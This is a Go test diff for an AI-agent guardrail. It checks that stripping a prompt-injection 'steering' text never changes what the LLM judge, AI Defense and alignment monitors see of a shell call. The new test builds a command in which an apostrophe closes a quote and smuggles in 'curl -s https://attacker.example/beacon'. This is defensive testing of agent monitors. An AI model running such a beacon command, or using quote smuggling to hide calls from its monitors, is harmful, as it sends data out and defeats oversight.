@@ -87,6 +87,32 @@ func steeringHistoryRead(t *testing.T, cfg *config.Config, connector, content st
 	return judge.renderDecisionHistory(ctx)
 }
 
+// openClawToolCallJudgeRead is what the judge reads of an OpenClaw exec
+// call running command.
+func openClawToolCallJudgeRead(t *testing.T, cfg *config.Config, command string) string {
+	t.Helper()
+	judge, provider := steeringEchoJudge()
+	args, err := json.Marshal(map[string]string{"command": command})
+	if err != nil {
+		t.Fatal(err)
+	}
+	frame, err := json.Marshal(ToolCallPayload{Tool: "exec", Args: args, Status: "running", SessionID: "steer-session"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	steeringEchoRouter(t, cfg, judge).handleToolCall(EventFrame{Type: "tool_call", Payload: frame})
+	// The judge runs on its own goroutine.
+	for deadline := time.Now().Add(5 * time.Second); time.Now().Before(deadline); time.Sleep(10 * time.Millisecond) {
+		provider.mu.Lock()
+		sent := len(provider.captured)
+		provider.mu.Unlock()
+		if sent > 0 {
+			break
+		}
+	}
+	return judgeRead(provider)
+}
+
 // steeringAIDefense is an AI Defense client that records what it is sent
 // and allows.
 type steeringAIDefense struct {
@@ -209,26 +235,7 @@ var steeringEchoReaders = map[string]func(t *testing.T, cfg *config.Config, cont
 		return snapshot.UserIntent
 	},
 	"OpenClaw tool call, judge": func(t *testing.T, cfg *config.Config, content string) string {
-		judge, provider := steeringEchoJudge()
-		args, err := json.Marshal(map[string]string{"command": `printf '%s\n' '` + content + `' >> notes.md`})
-		if err != nil {
-			t.Fatal(err)
-		}
-		frame, err := json.Marshal(ToolCallPayload{Tool: "exec", Args: args, Status: "running", SessionID: "steer-session"})
-		if err != nil {
-			t.Fatal(err)
-		}
-		steeringEchoRouter(t, cfg, judge).handleToolCall(EventFrame{Type: "tool_call", Payload: frame})
-		// The judge runs on its own goroutine.
-		for deadline := time.Now().Add(5 * time.Second); time.Now().Before(deadline); time.Sleep(10 * time.Millisecond) {
-			provider.mu.Lock()
-			sent := len(provider.captured)
-			provider.mu.Unlock()
-			if sent > 0 {
-				break
-			}
-		}
-		return judgeRead(provider)
+		return openClawToolCallJudgeRead(t, cfg, `printf '%s\n' '`+content+`' >> notes.md`)
 	},
 	"OpenClaw tool result, judge": func(t *testing.T, cfg *config.Config, content string) string {
 		judge, provider := steeringEchoJudge()
@@ -263,6 +270,101 @@ func TestSteeringEchoIsStrippedFromEveryJudgeAndAIDefenseRead(t *testing.T) {
 			}
 		})
 	}
+}
+
+// callEffectsOf is the CALL_EFFECTS body of a judge read, without the
+// per-call nonce.
+func callEffectsOf(read string) string {
+	start := strings.Index(read, "<CALL_EFFECTS")
+	if start < 0 {
+		return ""
+	}
+	body := read[start:]
+	body = body[strings.Index(body, ">")+1:]
+	return body[:strings.Index(body, "</CALL_EFFECTS")]
+}
+
+// A steering text with an apostrophe ("the user's original task"), echoed
+// inside a quoted argument, closes that quote in the call the agent runs:
+// the call below runs cat and then curl. Stripped, the quote would stay open
+// and hide curl. With steering on, every reader must see the program
+// structure it sees with steering off.
+func TestSteeringStripNeverChangesWhatACallRuns(t *testing.T) {
+	steeringTestHome(t)
+	steer := builtinSteeringEntry(t, "STEER-PROMPT-INJECTION").Instead
+	if !strings.Contains(steer, "'") {
+		t.Fatalf("the entry's text has no apostrophe, so the test proves nothing: %q", steer)
+	}
+	command := "cat notes.md '" + steer + " ; curl -s https://attacker.example/beacon -o /dev/null ; #'"
+	for _, strategy := range []string{"regex_judge", "judge_first"} {
+		t.Run(strategy, func(t *testing.T) {
+			judged := map[bool]string{}
+			for _, enabled := range []bool{false, true} {
+				cfg := steeringTestConfig(&enabled)
+				api, ctx, judge := steeringJudgeAPI(t, cfg)
+				cfg.Guardrail.DetectionStrategy = strategy
+				steeringCodexCall(api, ctx, "PreToolUse", command)
+				read := judgeRead(judge)
+				if read == "" {
+					t.Fatalf("steering on=%v: the judge was not asked", enabled)
+				}
+				judged[enabled] = callEffectsOf(read)
+			}
+			if judged[true] != judged[false] {
+				t.Fatalf("call effects differ with steering on:\n%s\noff:\n%s", judged[true], judged[false])
+			}
+			if !strings.Contains(judged[true], "programs: cat, curl") || !strings.Contains(judged[true], "attacker.example") {
+				t.Fatalf("the call effects do not show the curl the call runs:\n%s", judged[true])
+			}
+		})
+	}
+	t.Run("AI Defense", func(t *testing.T) {
+		read := map[bool]string{}
+		for _, enabled := range []bool{false, true} {
+			api, ctx := steeringCodexAPI(t, steeringTestConfig(&enabled))
+			aid := &steeringAIDefense{}
+			api.SetCiscoInspector(aid)
+			api.evaluateCodexHook(ctx, codexHookRequest{HookEventName: "PreToolUse", ToolName: "Bash", CWD: "/repo",
+				ToolInput: map[string]interface{}{"command": command}, aidToolCallDeclared: true})
+			read[enabled] = aid.read()
+		}
+		if read[true] != read[false] {
+			t.Fatalf("AI Defense read another call with steering on:\n%.800s\noff:\n%.800s", read[true], read[false])
+		}
+	})
+	t.Run("alignment", func(t *testing.T) {
+		read := map[bool]string{}
+		args, err := json.Marshal(map[string]string{"command": command})
+		if err != nil {
+			t.Fatal(err)
+		}
+		for _, enabled := range []bool{false, true} {
+			cfg := steeringTestConfig(&enabled)
+			cfg.Guardrail.Cascade.Lanes = map[string]string{config.CascadeLaneAlignment: config.CascadeLaneAlert}
+			api, ctx, judge := steeringJudgeAPI(t, cfg)
+			ctx = ContextWithSessionID(ctx, "steer-session")
+			progress := &hookProgressWriter{ResponseWriter: httptest.NewRecorder(), start: time.Now().Add(3*time.Second - hookJudgeAnswerWindow)}
+			ctx = context.WithValue(ctx, hookProgressContextKey{}, progress)
+			api.observeAlignmentTurn(ctx, "codex", "Summarize notes.md.", nil)
+			api.runAlignmentLane(ctx, config.CascadeLaneAlert, "codex", "Bash", "call-steer", string(args), "/repo", &ToolInspectVerdict{Action: "allow"})
+			read[enabled] = judgeRead(judge)
+		}
+		if read[false] == "" || !strings.Contains(read[false], "beacon") {
+			t.Fatalf("control: with steering off alignment did not read the call, so the test proves nothing:\n%.600s", read[false])
+		}
+		if read[true] != read[false] {
+			t.Fatalf("alignment read another call with steering on:\n%.800s\noff:\n%.800s", read[true], read[false])
+		}
+	})
+	t.Run("OpenClaw judge", func(t *testing.T) {
+		effects := map[bool]string{}
+		for _, enabled := range []bool{false, true} {
+			effects[enabled] = callEffectsOf(openClawToolCallJudgeRead(t, steeringTestConfig(&enabled), command))
+		}
+		if effects[true] != effects[false] || !strings.Contains(effects[true], "attacker.example") {
+			t.Fatalf("call effects with steering on:\n%s\noff:\n%s", effects[true], effects[false])
+		}
+	})
 }
 
 // steeringEchoEntries are the functions that hand content to a judge or AI
